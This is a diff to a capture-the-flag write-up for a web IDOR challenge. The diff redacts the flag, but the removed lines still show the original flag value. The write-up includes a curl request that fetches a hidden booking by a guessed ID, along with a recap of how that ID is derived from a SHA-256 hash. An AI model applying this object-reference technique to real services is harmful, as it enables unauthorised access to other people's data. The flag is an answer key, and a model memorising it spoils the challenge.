@@ -16,7 +16,7 @@ app never lists for us — the hidden one that holds the flag.
 - Category: **Web — IDOR (Insecure Direct Object Reference)**
 - Difficulty: **Easy/Medium (200 points)**
 - Service: `http://54.72.82.22:8330` (event-local; may be offline after the CTF)
-- Flag: `safctf{81a90dc817371a5aa190e8069ebcde2c}`
+- Flag: `safctf{REDACTED}`
 
 The solution is kept out of this section on purpose — it begins in Section 3.
 
@@ -214,7 +214,7 @@ curl -s http://54.72.82.22:8330/api/orders/d9522cdd54fa82760ecb6f83
 Expected output:
 
 ```json
-{"receipt":"safctf{81a90dc817371a5aa190e8069ebcde2c}"}
+{"receipt":"safctf{REDACTED}"}
 ```
 
 Unlike every other request (which gave the dummy "Two seats, balcony level."), **this one
@@ -248,10 +248,10 @@ The flag appeared directly in the JSON response of the hidden booking:
 curl -s http://54.72.82.22:8330/api/orders/d9522cdd54fa82760ecb6f83
 ```
 ```json
-{"receipt":"safctf{81a90dc817371a5aa190e8069ebcde2c}"}
+{"receipt":"safctf{REDACTED}"}
 ```
 
-**Flag:** `safctf{81a90dc817371a5aa190e8069ebcde2c}`
+**Flag:** `safctf{REDACTED}`
 
 To recap the exact retrieval path: list → spot `next_reference: TOUR-2402` → compute
 `sha256("TOUR-2402")` → take the first 24 hex chars → request `/api/orders/<that id>` → read
